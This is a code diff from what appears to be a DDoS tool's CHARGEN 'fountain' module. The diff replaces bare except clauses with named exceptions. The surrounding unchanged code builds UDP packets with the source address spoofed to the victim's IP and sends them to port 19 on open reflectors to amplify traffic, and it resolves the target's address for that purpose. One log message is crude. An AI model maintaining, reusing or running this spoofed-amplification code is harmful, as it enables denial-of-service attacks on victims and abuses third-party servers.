@@ -44,9 +44,9 @@ def fountainize(ip, rounds):
                     packet = IP(dst=r, src=ip) / UDP(sport=sport, dport=19) / Raw(load=payload)
                     send(packet, verbose=0)
                     print("[Info] [AI] [FOUNTAIN] Open 'spout' ["+str(n)+"] IS INTERACTING WITH ["+r+"] -> [AMPLIFYING!]")
-                except:
+                except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                     print("[Info] [AI] [FOUNTAIN] Open 'spout' ["+str(n)+"] FAILED to reach ["+r+"] -> [PASSING!]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [FOUNTAIN] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class CHARGEN(object):
@@ -58,7 +58,7 @@ class CHARGEN(object):
             target = target.replace('https://','')
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -67,7 +67,7 @@ class CHARGEN(object):
                 a = r.resolve(url.netloc, "A")
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [FOUNTAIN] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
